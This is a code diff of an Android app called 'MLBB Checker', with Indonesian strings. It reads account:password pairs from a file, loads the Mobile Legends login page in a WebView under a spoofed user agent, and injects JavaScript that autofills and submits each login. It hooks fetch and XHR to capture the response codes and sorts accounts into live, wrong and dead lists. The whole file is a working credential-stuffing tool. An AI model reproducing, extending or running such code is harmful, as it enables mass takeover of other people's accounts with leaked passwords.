@@ -1,6 +1,5 @@
 package com.example.mlbbchecker
 
-import android.content.Intent
 import android.net.Uri
 import android.os.Bundle
 import android.webkit.*
@@ -14,76 +13,50 @@ class MainActivity : ComponentActivity() {
     private lateinit var webView: WebView
     private val queue = ArrayDeque<Pair<String, String>>()
     private var busy = false
+    private var uiReady = false
     private val live = mutableListOf<String>()
     private val wrong = mutableListOf<String>()
     private val die = mutableListOf<String>()
-    private var currentEntry: String = ""
+    private val other = mutableListOf<String>()
+    private var currentEntry = ""
 
     private val filePickerLauncher = registerForActivityResult(
         ActivityResultContracts.GetContent()
-    ) { uri: Uri? ->
-        if (uri != null) {
-            try {
-                loadFromUri(uri)
-            } catch (e: Exception) {
-                Toast.makeText(this, "Gagal baca file: ${e.message}", Toast.LENGTH_LONG).show()
-            }
-        }
-    }
+    ) { uri: Uri? -> if (uri != null) loadFromUri(uri) }
 
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
         webView = WebView(this); setContentView(webView)
         webView.settings.apply {
-            javaScriptEnabled = true
-            domStorageEnabled = true
+            javaScriptEnabled = true; domStorageEnabled = true
             userAgentString = "Mozilla/5.0 (Linux; Android 14; TECNO AE10 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/159.0.8154.107 Mobile Safari/537.36;UniWebView;mtakit"
         }
         webView.addJavascriptInterface(Bridge(), "AndroidBridge")
         webView.webViewClient = object : WebViewClient() {
             override fun onPageFinished(v: WebView?, url: String?) {
                 v?.evaluateJavascript(JS_INJECT, null)
-                if (url?.contains("login-new") == true && queue.isEmpty() && !busy) {
-                    v?.loadUrl("javascript:document.body.innerHTML='<div style=\"padding:30px;text-align:center;background:#1a1a1a;color:#fff;font-family:monospace;\"><h2 style=\"color:#0f0\">MLBB Checker</h2><p>Pilih file list.txt dari HP kamu</p><button id=\"pickBtn\" style=\"padding:15px 30px;font-size:18px;background:#007bff;color:#fff;border:none;border-radius:8px;\">PILIH FILE</button></div><script>document.getElementById(\"pickBtn\").onclick=function(){AndroidBridge.pickFile();}</script>'")
+                if (url?.contains("login-new") == true && !uiReady) {
+                    uiReady = true
+                    v?.postDelayed({ v.evaluateJavascript("showPicker()", null) }, 1500)
                 }
             }
         }
         webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new")
     }
 
-    fun doPickFile() {
-        try {
-            filePickerLauncher.launch("text/plain")
-        } catch (e: Exception) {
-            Toast.makeText(this, "Gagal buka file picker: ${e.message}", Toast.LENGTH_LONG).show()
-        }
-    }
+    fun doPickFile() { try { filePickerLauncher.launch("text/plain") } catch (e: Exception) {} }
 
     private fun loadFromUri(uri: Uri) {
         try {
-            val inputStream = contentResolver.openInputStream(uri) ?: return
-            val reader = InputStreamReader(inputStream)
-            val lines = reader.readLines()
-            reader.close()
-            inputStream.close()
-
+            val lines = InputStreamReader(contentResolver.openInputStream(uri)).readLines()
             lines.filter { ":" in it && !it.startsWith("#") }.forEach {
                 val p = it.split(":", limit = 2)
-                if (p.size == 2 && p[0].isNotBlank() && p[1].isNotBlank()) {
-                    queue.add(p[0] to p[1])
-                }
+                if (p.size == 2 && p[0].isNotBlank() && p[1].isNotBlank()) queue.add(p[0] to p[1])
             }
-
-            if (queue.isEmpty()) {
-                Toast.makeText(this, "File kosong atau format salah!", Toast.LENGTH_LONG).show()
-                return
-            }
-
-            Toast.makeText(this, "${queue.size} akun dimuat. Mulai checking...", Toast.LENGTH_SHORT).show()
-            next()
-        } catch (e: Exception) {
-            Toast.makeText(this, "Error baca file: ${e.message}", Toast.LENGTH_LONG).show()
-        }
+            webView.evaluateJavascript("hidePicker();log('dimuat ${queue.size} akun');", null)
+            if (queue.isEmpty()) Toast.makeText(this, "File kosong!", Toast.LENGTH_LONG).show()
+            else next()
+        } catch (e: Exception) { Toast.makeText(this, "Err: ${e.message}", Toast.LENGTH_LONG).show() }
     }
 
     private fun next() {
@@ -96,57 +69,39 @@ class MainActivity : ComponentActivity() {
 
     private fun selesai() {
         val dir = getExternalFilesDir(null)
-        mapOf("live.txt" to live, "wrong.txt" to wrong, "die.txt" to die).forEach { (n, l) ->
-            if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n"))
-        }
-        runOnUiThread {
-            webView.loadUrl("""javascript:document.body.innerHTML='<div style="padding:20px;background:#1a1a1a;color:#fff;font-family:monospace;"><h2 style="color:#0f0">SELESAI!</h2><p>LIVE: ${live.size}</p><p>WRONG: ${wrong.size}</p><p>DIE: ${die.size}</p><p style="color:#aaa;margin-top:20px;">File hasil disimpan di folder Android/data/com.example.mlbbchecker/files/</p></div>'""")
-        }
+        mapOf("live.txt" to live, "wrong.txt" to wrong, "die.txt" to die, "other.txt" to other)
+            .forEach { (n, l) -> if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n")) }
+        webView.evaluateJavascript("hidePicker();log('SELESAI LIVE:${live.size} WRONG:${wrong.size} DIE:${die.size} OTHER:${other.size}');", null)
     }
 
     inner class Bridge {
         @JavascriptInterface fun onResult(json: String) {
             runOnUiThread {
-                val acc = Regex("\"acc\":\"([^\"]*)\"").find(json)?.groupValues?.get(1) ?: "?"
-                val code = Regex("\"code\":(\\d+)").find(json)?.groupValues?.get(1)?.toIntOrNull() ?: -1
-                val entry = currentEntry
+                val code = Regex("\"code\":(-?\\d+)").find(json)?.groupValues?.get(1)?.toIntOrNull() ?: -1
                 when {
-                    code == 0 || code == 1086 -> live.add(entry)
-                    code == 1002 -> wrong.add(entry)
-                    code == 1001 -> die.add(entry)
+                    code == 0 || code == 1086 -> live.add(currentEntry)
+                    code == 1002 -> wrong.add(currentEntry)
+                    code == 1001 -> die.add(currentEntry)
+                    else -> other.add(currentEntry)
                 }
-                busy = false
-                next()
+                busy = false; next()
             }
         }
-
-        @JavascriptInterface fun pickFile() {
-            runOnUiThread { doPickFile() }
-        }
+        @JavascriptInterface fun pickFile() { runOnUiThread { doPickFile() } }
     }
 
     companion object {
         private val JS_INJECT = """
-const OF=window.fetch; window.fetch=async(...a)=>{
-  const r=await OF(...a);
-  if(String(a[0]).includes('accountmtapi')){
-    try{const d=await r.clone().json(); AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}catch(e){}
-  } return r;
-};
-const setVal=(el,v)=>{
-  Object.getOwnPropertyDescriptor(Object.getPrototypeOf(el),'value').set.call(el,v);
-  el.dispatchEvent(new Event('input',{bubbles:true}));
-  el.dispatchEvent(new Event('change',{bubbles:true}));
-};
-function doLogin(acc,pwd,t){ t=t||0; window.__acc=acc;
-  const ins=[...document.querySelectorAll('input')];
-  const p=ins.find(i=>i.type==='password'), u=ins.find(i=>i.type!=='password');
-  if(!u||!p){ if(t<20) setTimeout(()=>doLogin(acc,pwd,t+1),300); else AndroidBridge.onResult(JSON.stringify({acc,code:-1})); return; }
-  setVal(u,acc); setVal(p,pwd);
-  const btn=[...document.querySelectorAll('button,div,span,a')].find(b=>/login/i.test(b.textContent)&&b.offsetParent);
-  if(btn) btn.click(); else if(u.form) u.form.requestSubmit();
-  setTimeout(()=>{ if(window.__acc===acc) AndroidBridge.onResult(JSON.stringify({acc,code:-1})); },8000);
-}
+function ensureLog(){var b=document.getElementById('mllog');if(!b){b=document.createElement('div');b.id='mllog';b.style='position:fixed;left:0;right:0;bottom:0;max-height:40vh;overflow:auto;background:#000;color:#0f0;font:12px monospace;padding:6px;z-index:999999;';document.body.appendChild(b);}return b;}
+function log(m){var b=ensureLog();var d=document.createElement('div');d.textContent=m;b.appendChild(d);b.scrollTop=b.scrollHeight;}
+function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;">PILIH FILE</button>';d.querySelector('button').onclick=function(){AndroidBridge.pickFile();};document.body.appendChild(d);}
+function hidePicker(){var p=document.getElementById('mlpick');if(p)p.remove();}
+var XO=XMLHttpRequest.prototype.open,XS=XMLHttpRequest.prototype.send;
+XMLHttpRequest.prototype.open=function(m,u){this.__u=u;return XO.apply(this,arguments);};
+XMLHttpRequest.prototype.send=function(){var s=this;s.addEventListener('load',function(){try{if(String(s.__u).indexOf('accountmtapi')>=0){var d=JSON.parse(s.responseText);log('XHR '+window.__acc+' code='+d.code+' msg='+(d.message||''));AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){log('XHR parse err');}});return XS.apply(this,arguments);};
+var OF=window.fetch;window.fetch=async function(){var a=arguments;var r=await OF.apply(null,a);try{if(String(a[0]).indexOf('accountmtapi')>=0){var d=await r.clone().json();log('FETCH '+window.__acc+' code='+d.code);AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){}return r;};
+function setVal(el,v){var d=Object.getOwnPropertyDescriptor(Object.getPrototypeOf(el),'value');d.set.call(el,v);el.dispatchEvent(new Event('input',{bubbles:true}));el.dispatchEvent(new Event('change',{bubbles:true}));}
+function doLogin(acc,pwd,t){t=t||0;window.__acc=acc;var ins=[].slice.call(document.querySelectorAll('input'));var p=ins.filter(function(i){return i.type==='password';})[0];var u=ins.filter(function(i){return i.type!=='password';})[0];if(!u||!p){if(t<15){log('no input #'+t+' inputs='+ins.length);setTimeout(function(){doLogin(acc,pwd,t+1);},400);}else{log('NO INPUT. inputs='+ins.length+' body='+(document.body?document.body.innerText.substring(0,40):'null'));AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}return;}log('input OK u='+u.type+' p='+p.type);setVal(u,acc);setVal(p,pwd);var els=[].slice.call(document.querySelectorAll('button,div,span,a'));var btn=null;for(var i=0;i<els.length;i++){if(/login/i.test(els[i].textContent)&&els[i].offsetParent){btn=els[i];break;}}if(btn){log('click login');btn.click();}else if(u.form){log('submit form');u.form.requestSubmit();}else{log('NO BUTTON');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));return;}setTimeout(function(){if(window.__acc===acc){log('TIMEOUT '+acc);AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}},9000);}
 """.trimIndent()
     }
 }
